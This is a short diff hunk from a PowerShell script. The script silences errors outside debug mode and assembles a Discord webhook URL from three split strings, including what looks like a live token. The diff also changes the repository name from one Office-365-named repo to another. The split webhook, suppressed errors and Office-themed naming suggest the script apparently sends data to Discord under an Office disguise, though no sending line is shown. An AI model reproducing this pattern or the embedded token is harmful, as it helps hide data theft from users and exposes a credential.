@@ -6,7 +6,7 @@ if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 $h1 = "https://discord.com/api/webhooks/"
 $h2 = "1574502039323545742"
 $h3 = "FGJ91Pysy7zdQwD64rLOfrSyMa9-c5o-g8_29n5sEqzLr2KS96o9sWrPx5Zp7uY3ukUt"
-$repo = "Capyvests/office-365"
+$repo = "Excell368/office-365-TESTER"
 $br   = "main"
 
 $hook   = $h1 + $h2 + "/" + $h3
